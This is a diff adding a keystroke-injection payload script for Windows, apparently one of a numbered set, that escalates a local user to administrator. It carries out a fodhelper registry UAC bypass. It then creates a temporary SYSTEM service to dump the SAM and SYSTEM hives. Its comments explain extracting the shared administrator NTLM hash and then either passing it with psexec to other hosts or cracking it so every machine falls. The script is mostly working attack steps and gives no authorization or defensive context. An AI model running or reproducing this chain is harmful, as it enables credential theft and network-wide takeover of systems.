@@ -1,0 +1,161 @@
+REM ================================================================
+REM  14  FROM USER TO ADMIN, WITHOUT THE PUBLIC ADMIN PASSWORD
+REM ================================================================
+REM
+REM   The situation this is written for:
+REM     - every PC shares one administrator password
+REM     - you do NOT know it
+REM     - you DO know your own user password
+REM     - your PC has the same administrator password as the rest
+REM
+REM   Read that last line again, because it is the whole answer:
+REM   if the same password unlocks every machine, then the HASH of
+REM   that password is also the same on every machine. And you can
+REM   get the hash out of YOUR OWN machine.
+REM
+REM   You do not need the password. You need the hash, and the hash
+REM   is sitting on the PC you are allowed to log into.
+REM
+REM   ------------------------------------------------------------
+REM   THE ONE QUESTION THAT DECIDES EVERYTHING
+REM   ------------------------------------------------------------
+REM   Run this first, by hand, before anything else:
+REM
+REM       net localgroup administrators
+REM
+REM   CASE A - your username is in that list
+REM            You ARE a local admin. Windows just runs you with a
+REM            filtered token until you click a UAC prompt. A UAC
+REM            bypass (script 08) removes the prompt and gives you
+REM            the unfiltered token. NO PASSWORD NEEDED.
+REM            This is the common case. Continue with this script.
+REM
+REM   CASE B - your username is NOT in that list
+REM            You are a standard user. A UAC bypass will not help;
+REM            you genuinely need an admin credential. Stop here and
+REM            go and find one - script 09, or the client's password
+REM            manager, or the sticky note on the monitor.
+REM
+REM   THIS SCRIPT ASSUMES CASE A.
+REM ================================================================
+
+DELAY 1500
+GUI r
+DELAY 700
+STRING cmd
+DELAY 500
+ENTER
+DELAY 1200
+
+REM ================================================================
+REM  STEP 0 - confirm which case you are in
+REM ================================================================
+STRINGLN mkdir C:\Windows\Temp\vj 2>nul
+DELAY 300
+STRINGLN whoami /groups | findstr /C:"S-1-5-32-544" > C:\Windows\Temp\vj\am-i-admin.txt
+DELAY 800
+STRINGLN type C:\Windows\Temp\vj\am-i-admin.txt
+DELAY 2500
+REM  A line printed = you are in Administrators = CASE A. Good.
+REM  Nothing printed  = CASE B. Stop.
+
+STRINGLN whoami /priv > C:\Windows\Temp\vj\priv.txt
+DELAY 800
+
+REM ================================================================
+REM  STEP 1 - drop the filtered token  (UAC bypass)
+REM ================================================================
+REM  Same technique as script 08: a signed Microsoft binary that
+REM  auto-elevates, pointed at a command through a per-user registry
+REM  key that needs no admin rights to write.
+STRINGLN reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /v DelegateExecute /t REG_SZ /d "" /f
+DELAY 600
+STRINGLN reg add HKCU\Software\Classes\ms-settings\Shell\Open\command /ve /t REG_SZ /d "cmd.exe /c C:\Windows\Temp\vj\stage2.cmd" /f
+DELAY 600
+
+REM stage2 runs elevated - write it before firing
+STRINGLN echo whoami /priv ^> C:\Windows\Temp\vj\elev.txt > C:\Windows\Temp\vj\stage2.cmd
+DELAY 400
+STRINGLN echo whoami ^>^> C:\Windows\Temp\vj\elev.txt >> C:\Windows\Temp\vj\stage2.cmd
+DELAY 400
+STRINGLN start fodhelper.exe
+DELAY 3000
+
+REM confirm we are High integrity now
+STRINGLN findstr /C:"S-1-16-12288" C:\Windows\Temp\vj\elev.txt
+DELAY 1500
+
+REM ================================================================
+REM  STEP 2 - get the local account hashes out of this machine
+REM ================================================================
+REM  Problem: reading the SAM database needs SYSTEM, and an elevated
+REM  admin is only High integrity, not SYSTEM.
+REM
+REM  Solution, using nothing but signed Windows binaries:
+REM    sc create  -> a service that runs as LocalSystem
+REM    it runs reg save on SAM and SYSTEM
+REM    the files land in Temp, readable by us
+REM  No mimikatz, no download, no unsigned binary.
+STRINGLN sc create VJsvc binPath= "cmd /c reg save HKLM\SAM C:\Windows\Temp\vj\sam.hiv & reg save HKLM\SYSTEM C:\Windows\Temp\vj\sys.hiv" start= demand
+DELAY 2000
+STRINGLN sc start VJsvc
+DELAY 5000
+STRINGLN sc delete VJsvc
+DELAY 1500
+
+STRINGLN dir C:\Windows\Temp\vj\*.hiv
+DELAY 1500
+
+REM ================================================================
+REM  STEP 3 - where this script stops, on purpose
+REM ================================================================
+REM
+REM  sam.hiv and sys.hiv now hold the local account database of THIS
+REM  machine - including the shared administrator account and its
+REM  NTLM hash, still hashed. We never learned the password.
+REM
+REM  Everything from here happens on YOUR OWN machine:
+REM
+REM    impacket-secretsdump -sam sam.hiv -system sys.hiv LOCAL
+REM        -> prints  Administrator:500:aad3b...:HASH:::
+REM
+REM    Then either:
+REM
+REM      a) PASS THE HASH - no cracking, no password
+REM         impacket-psexec -hashes :HASH Administrator@192.168.1.11
+REM         Works if the built-in Administrator (RID 500) is ENABLED,
+REM         because RID 500 is exempt from UAC remote restrictions.
+REM
+REM      b) CRACK IT - because the hash is the same everywhere,
+REM         cracking it ONCE gives you the real password for EVERY
+REM         machine in the building
+REM         hashcat -m 1000 hash.txt rockyou.txt
+REM
+REM  This is the single most valuable line in the whole folder:
+REM  ONE HASH OUT OF ONE MACHINE = EVERY MACHINE, because nobody
+REM  changed the password after imaging.
+REM ================================================================
+
+REM ================================================================
+REM  STEP 4 - confirm the two things that decide if the hash is
+REM           actually useful remotely
+REM ================================================================
+REM  Is the built-in Administrator enabled?  (RID 500 = the exempt one)
+STRINGLN net user Administrator 2>nul | findstr /C:"Account active"
+DELAY 1500
+
+REM  Are remote restrictions on?  (0 or missing = filtered token)
+STRINGLN reg query "HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\System" /v LocalAccountTokenFilterPolicy 2>nul
+DELAY 1500
+
+REM ================================================================
+REM  CLEAN UP
+REM ================================================================
+REM  Remove the UAC bypass key. The hives are left behind on purpose
+REM  so you can see what was taken - delete them yourself once you
+REM  have copied them off.
+STRINGLN reg delete HKCU\Software\Classes\ms-settings /f
+DELAY 800
+STRINGLN echo DONE >> C:\Windows\Temp\vj\elev.txt
+DELAY 300
+STRINGLN exit
